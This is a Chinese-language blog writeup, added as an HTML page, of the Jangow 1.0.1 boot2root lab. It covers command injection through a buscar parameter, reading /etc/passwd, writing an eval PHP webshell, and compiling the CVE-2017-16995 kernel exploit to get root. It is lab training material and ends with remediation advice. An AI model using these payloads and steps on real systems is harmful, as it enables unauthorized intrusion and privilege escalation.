@@ -1,0 +1,350 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>VulnLab Jangow 1.0.1 Writeup - gz2008的技术博客</title>
+  <style>
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      padding: 40px 20px;
+      color: #1e293b;
+      background: #f6f9fc;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", sans-serif;
+      line-height: 1.8;
+    }
+    .container {
+      max-width: 900px;
+      margin: auto;
+      padding: 40px;
+      background: #fff;
+      border-radius: 8px;
+      box-shadow: 0 10px 30px rgba(0, 0, 0, .05);
+    }
+    .back-link { color: #2563eb; text-decoration: none; }
+    h1 {
+      margin: 20px 0;
+      padding-bottom: 15px;
+      border-bottom: 2px solid #eef2f6;
+      color: #0f172a;
+      font-size: 2rem;
+      line-height: 1.35;
+    }
+    h2 {
+      margin-top: 34px;
+      padding-left: 10px;
+      border-left: 4px solid #3b82f6;
+      font-size: 1.4rem;
+    }
+    h3 { margin-top: 26px; color: #1d4ed8; font-size: 1.1rem; }
+    p, li { color: #475569; }
+    code {
+      padding: 2px 5px;
+      border-radius: 4px;
+      background: #f1f5f9;
+      color: #be123c;
+      overflow-wrap: anywhere;
+    }
+    pre {
+      padding: 15px;
+      border-radius: 6px;
+      background: #1e293b;
+      color: #e2e8f0;
+      overflow-x: auto;
+    }
+    pre code { padding: 0; background: none; color: inherit; }
+    table {
+      width: 100%;
+      margin: 18px 0;
+      border-collapse: collapse;
+      font-size: .94rem;
+    }
+    th, td {
+      padding: 10px 12px;
+      border: 1px solid #e2e8f0;
+      text-align: left;
+      vertical-align: top;
+    }
+    th { background: #eff6ff; color: #1e3a8a; }
+    .note {
+      margin: 18px 0;
+      padding: 12px 16px;
+      border-left: 4px solid #f97316;
+      background: #fff7ed;
+      color: #9a3412;
+    }
+    .success {
+      margin: 18px 0;
+      padding: 12px 16px;
+      border-left: 4px solid #22c55e;
+      background: #f0fdf4;
+      color: #166534;
+    }
+    figure { margin: 24px 0; }
+    figure img {
+      display: block;
+      width: 100%;
+      height: auto;
+      border: 1px solid #dbe3ee;
+      border-radius: 8px;
+    }
+    figcaption { margin-top: 8px; color: #64748b; font-size: .9rem; }
+    @media (max-width: 600px) {
+      body { padding: 0; }
+      .container { padding: 24px 18px; }
+      h1 { font-size: 1.65rem; }
+      table { display: block; overflow-x: auto; }
+    }
+  </style>
+</head>
+<body>
+<main class="container">
+  <a class="back-link" href="index.html">← 返回 VulnLab 首页</a>
+  <h1>VulnLab Jangow 1.0.1 Writeup</h1>
+  <p>Boot2Root / Web / Linux · 难度 Easy · 日期：2026-12-14</p>
+  <div class="note">
+    本文只记录本地授权靶场。数据库口令等与通关无关的敏感信息已在发布稿中脱敏。
+  </div>
+
+  <h2>一、概览</h2>
+  <table>
+    <tbody>
+      <tr><th>平台</th><td>VulnLab</td></tr>
+      <tr><th>靶机</th><td>Jangow 1.0.1</td></tr>
+      <tr><th>类型</th><td>Boot2Root / Web / Linux 提权</td></tr>
+      <tr><th>目标</th><td>从 Web 服务获取低权限 Shell，并进一步提权到 <code>root</code></td></tr>
+      <tr><th>环境</th><td>Ubuntu 16.04.1 LTS，Linux 4.4.0-31-generic</td></tr>
+    </tbody>
+  </table>
+  <p>
+    入口是隐藏参数导致的命令注入，随后通过 PHP WebShell 获得可持续操作的会话，
+    最后利用 4.4.0-31 内核对应的 CVE-2017-16995 提权。
+  </p>
+
+  <h2>二、信息收集</h2>
+  <p>首先使用 Nmap 对目标进行服务和操作系统探测：</p>
+  <pre><code>nmap -T4 -A -v 192.168.8.150</code></pre>
+  <p>关键结果如下：</p>
+  <pre><code>PORT   STATE SERVICE VERSION
+21/tcp open  ftp     vsftpd 3.0.3
+80/tcp open  http    Apache httpd 2.4.18
+
+http-title: Index of /
+OS details: Linux 3.10 - 4.11, Linux 3.2 - 4.9, Linux 4.4</code></pre>
+  <figure>
+    <img src="assets/01-nmap.png" alt="Nmap 扫描结果">
+    <figcaption>图 1：Nmap 扫描发现 FTP 与 Web 服务，操作系统范围指向 Linux 4.x。</figcaption>
+  </figure>
+  <p>
+    从扫描结果可以得到两个主要攻击面：FTP 服务和 Web 服务。Web 根目录开启了目录浏览，
+    而且只有一个 <code>site/</code> 目录，因此先尝试 FTP，再转向 Web。
+  </p>
+
+  <h2>三、FTP 与 Web 入口</h2>
+  <p>使用 <code>anonymous</code> 用户尝试匿名登录 FTP，服务器返回拒绝访问：</p>
+  <figure>
+    <img src="assets/02-ftp-anonymous-denied.png" alt="FTP 匿名登录被拒绝">
+    <figcaption>图 2：匿名 FTP 登录失败。</figcaption>
+  </figure>
+  <p>匿名登录失败后，访问 Web 服务：</p>
+  <pre><code>http://192.168.8.150/site/</code></pre>
+  <p>页面是一个基于 Start Bootstrap 的模板站：</p>
+  <figure>
+    <img src="assets/03-site-homepage.png" alt="模板站首页">
+    <figcaption>图 3：Web 入口是一个 Bootstrap 模板站。</figcaption>
+  </figure>
+  <p>
+    导航栏中存在一个正常模板里没有的菜单项 <code>Buscar</code>，这是西班牙语中的“搜索”。
+    点击后进入：
+  </p>
+  <pre><code>http://192.168.8.150/site/busque.php?buscar=</code></pre>
+  <p>页面内容为空，但参数名 <code>buscar</code> 和文件 <code>busque.php</code> 都直接暴露了功能入口：</p>
+  <figure>
+    <img src="assets/04-buscar-blank.png" alt="Buscar 页面">
+    <figcaption>图 4：Buscar 页面返回空白，URL 中保留了可测试的 <code>buscar</code> 参数。</figcaption>
+  </figure>
+
+  <h2>四、确认命令注入</h2>
+  <p>先给 <code>buscar</code> 传入最简单的系统命令：</p>
+  <pre><code>http://192.168.8.150/site/busque.php?buscar=whoami</code></pre>
+  <p>页面返回 <code>www-data</code>，说明 Web 服务把参数内容作为系统命令执行了：</p>
+  <figure>
+    <img src="assets/05-whoami.png" alt="命令注入返回 www-data">
+    <figcaption>图 5：<code>whoami</code> 成功执行并返回 Web 服务用户。</figcaption>
+  </figure>
+  <p>为了确认根因，可以通过 Burp Suite 读取当前 PHP 文件本身：</p>
+  <pre><code>GET /site/busque.php?buscar=cat+busque.php HTTP/1.1
+Host: 192.168.8.150</code></pre>
+  <p>响应中可以看到完整源码：</p>
+  <pre><code>&lt;?php system($_GET['buscar']); ?&gt;</code></pre>
+  <figure>
+    <img src="assets/06-source-code.png" alt="通过 Burp 读取 busque.php 源码">
+    <figcaption>图 6：源码直接调用 <code>system()</code>，没有过滤或转义。</figcaption>
+  </figure>
+  <p>
+    <code>buscar</code> 的完整值会直接交给 <code>system()</code>，因此攻击者可以执行任意系统命令。
+    在 Burp 中修改请求时，命令里的空格需要进行 URL 编码，例如使用 <code>%20</code> 或 <code>+</code>。
+  </p>
+
+  <h2>五、枚举站点文件</h2>
+  <p>使用命令注入列出当前目录：</p>
+  <pre><code>?buscar=ls+-la</code></pre>
+  <figure>
+    <img src="assets/07-directory-listing.png" alt="列出 Web 目录">
+    <figcaption>图 7：当前目录中存在 <code>wordpress/</code> 及其配置文件。</figcaption>
+  </figure>
+  <p>
+    输出中可以看到 <code>wordpress/</code> 及其中的 <code>config.php</code>。
+    <code>config.php</code> 泄露了数据库连接信息，但该账号未能用于 FTP 登录，说明它并不是系统账号。
+    与通关相关的重点是：这里已经确认 Web 进程拥有 <code>/var/www/html/site</code> 的写权限，
+    可以在后续写入 WebShell。
+  </p>
+  <p>继续读取系统用户信息：</p>
+  <pre><code>?buscar=cat+/etc/passwd</code></pre>
+  <figure>
+    <img src="assets/08-passwd.png" alt="读取 /etc/passwd">
+    <figcaption>图 8：系统用户列表显示 <code>www-data</code> 和普通用户 <code>jangow01</code>。</figcaption>
+  </figure>
+
+  <h2>六、获取可用会话</h2>
+  <p>在外部扫描中，22 端口没有直接开放，因此通过命令注入在靶机内部检查 SSH：</p>
+  <pre><code>?buscar=nc+-zv+127.0.0.1+22+2%3E%261</code></pre>
+  <figure>
+    <img src="assets/09-ssh-internal-port.png" alt="靶机内部 22 端口可连接">
+    <figcaption>图 9：靶机内部可以连接 22 端口，但外部入口不可用。</figcaption>
+  </figure>
+  <p>
+    既然已经拥有任意命令执行能力，就不再继续依赖 SSH，而是写入一个可被蚁剑管理的 PHP WebShell：
+  </p>
+  <pre><code>http://192.168.8.150/site/busque.php?buscar=echo%20%27%3C%3Fphp%20eval(%24_POST%5B%22c%22%5D)%3B%3F%3E%27%20%3E%20/var/www/html/site/y.php</code></pre>
+  <p>等价的执行逻辑为：</p>
+  <pre><code>echo '&lt;?php eval($_POST["c"]);?&gt;' &gt; /var/www/html/site/y.php</code></pre>
+  <p>随后在蚁剑中填写以下配置并连接：</p>
+  <pre><code>URL:    http://192.168.8.150/site/y.php
+密码:   c
+类型:   PHP
+编码:   UTF8
+编码器: default</code></pre>
+  <figure>
+    <img src="assets/10-antsword-connected.png" alt="蚁剑成功连接 WebShell">
+    <figcaption>图 10：蚁剑成功添加 <code>y.php</code> 会话。</figcaption>
+  </figure>
+
+  <h2>七、提权信息收集</h2>
+  <p>在虚拟终端中检查内核、当前权限和编译器：</p>
+  <pre><code>uname -a
+id
+which gcc</code></pre>
+  <p>结果如下：</p>
+  <pre><code>Linux jangow01 4.4.0-31-generic #50-Ubuntu SMP ... x86_64 GNU/Linux
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+/usr/bin/gcc</code></pre>
+  <figure>
+    <img src="assets/11-system-info.png" alt="确认内核版本与 gcc">
+    <figcaption>图 11：目标内核为 4.4.0-31-generic，并且已经安装 gcc。</figcaption>
+  </figure>
+  <p>
+    该内核对应 CVE-2017-16995。漏洞位于 Linux 内核 eBPF 验证器，
+    可被普通用户利用以实现权限提升。目标上已经安装 <code>gcc</code>，因此可以直接上传源码并本地编译。
+  </p>
+
+  <h2>八、上传并编译 EXP</h2>
+  <p>使用 Exploit-DB 45010 的利用代码，通过蚁剑上传到 Web 目录：</p>
+  <pre><code>/var/www/html/site/CVE-2017-16995_45010.c</code></pre>
+  <figure>
+    <img src="assets/12-exp-uploaded.png" alt="上传 EXP 源码">
+    <figcaption>图 12：EXP 源码已上传到目标。</figcaption>
+  </figure>
+  <p>随后编译并添加执行权限：</p>
+  <pre><code>cd /var/www/html/site
+gcc -o exp CVE-2017-16995_45010.c
+chmod +x exp
+ls -la exp</code></pre>
+
+  <h2>九、处理无 TTY 导致的静默退出</h2>
+  <p>第一次直接执行：</p>
+  <pre><code>./exp
+id</code></pre>
+  <p>EXP 没有任何输出，<code>id</code> 仍为 <code>www-data</code>：</p>
+  <figure>
+    <img src="assets/13-exp-failed-without-tty.png" alt="直接执行 EXP 没有输出">
+    <figcaption>图 13：直接执行后权限没有变化，退出码仍为 0。</figcaption>
+  </figure>
+  <p>进一步检查：</p>
+  <pre><code>./exp 2&gt;&amp;1
+echo "退出码=$?"
+cat /proc/sys/kernel/unprivileged_bpf_disabled</code></pre>
+  <p>
+    结果显示退出码为 0，且 <code>unprivileged_bpf_disabled</code> 为 0。
+    EXP 本身没有崩溃，stderr 也没有被吞掉。
+  </p>
+  <p>原因在利用代码最后一步：</p>
+  <pre><code>if (execl("/bin/sh", "/bin/sh", NULL)) {</code></pre>
+  <p>
+    提权成功后，EXP 会直接执行一个交互式 <code>sh</code>。
+    但蚁剑虚拟终端不是完整的 TTY，交互式 Shell 启动后立即退出，所以看不到提权结果。
+  </p>
+  <p>使用 <code>script</code> 分配一个伪终端即可保留这个 Shell：</p>
+  <pre><code>script -qc "/var/www/html/site/exp" /dev/null</code></pre>
+  <p>
+    执行后可以看到 <code>credentials patched, launching shell...</code>，
+    并使用 <code>id</code> 确认当前用户已经变为 <code>root</code>：
+  </p>
+  <figure>
+    <img src="assets/14-root-shell.png" alt="通过 script 保留伪终端并成功提权">
+    <figcaption>图 14：<code>script</code> 保留伪终端后，EXP 成功输出 root 身份。</figcaption>
+  </figure>
+
+  <h2>十、读取 Proof</h2>
+  <p>将需要在 root Shell 中执行的命令通过管道送入 EXP：</p>
+  <pre><code>echo 'id; ls -la /root; cat /root/proof.txt' \
+  | script -qc "/var/www/html/site/exp" /dev/null</code></pre>
+  <p>关键输出如下：</p>
+  <pre><code># uid=0(root) gid=0(root) groups=0(root),33(www-data)
+total 36
+drwx------  4 root root 4096 Oct 31  2021 .
+drwxr-xr-x 24 root root 4096 Jun 10  2021 ..
+-rw-r--r--  1 root root 2439 Oct 31  2021 proof.txt
+...
+da39a3ee5e6b4b0d3255bfef95601890afd80709</code></pre>
+  <div class="success">
+    <strong>最终证明值：</strong>
+    <code>da39a3ee5e6b4b0d3255bfef95601890afd80709</code>
+  </div>
+  <p>该值同时也是空字符串的 SHA-1，属于镜像作者设置的彩蛋。</p>
+
+  <h2>十一、通关链路</h2>
+  <pre><code>Nmap 发现 Web 服务
+        ↓
+访问 site/，发现 Buscar 功能
+        ↓
+whoami 确认 system() 命令注入
+        ↓
+读取配置和用户信息
+        ↓
+写 eval WebShell，使用蚁剑获得会话
+        ↓
+上传并编译 CVE-2017-16995 EXP
+        ↓
+使用 script 提供伪终端
+        ↓
+提权到 root 并读取 /root/proof.txt</code></pre>
+
+  <h2>十二、总结</h2>
+  <ol>
+    <li>模板站中出现异常菜单项和参数名时，应优先检查作者额外添加的功能。</li>
+    <li><code>system($_GET[...])</code> 会把用户输入直接交给 Shell，属于高危命令注入。</li>
+    <li>有命令执行漏洞时，可以根据环境选择反向 Shell、WebShell 或文件管理工具，而不是死磕单个端口。</li>
+    <li>内核 EXP 提权后在 <code>execl("/bin/sh")</code> 处退出时，可以尝试用 <code>script</code> 分配伪终端。</li>
+    <li>修复方向包括禁止直接拼接 Shell 命令、禁用危险 PHP 函数、及时更新内核，并避免网站目录对 Web 用户可写。</li>
+  </ol>
+
+  <h2>参考</h2>
+  <ul>
+    <li><a href="https://www.vulnhub.com/entry/jangow-101,754/">VulnHub - Jangow 1.0.1 镜像页</a></li>
+    <li><a href="https://www.exploit-db.com/exploits/45010">Exploit-DB 45010 - CVE-2017-16995</a></li>
+  </ul>
+</main>
+</body>
+</html>
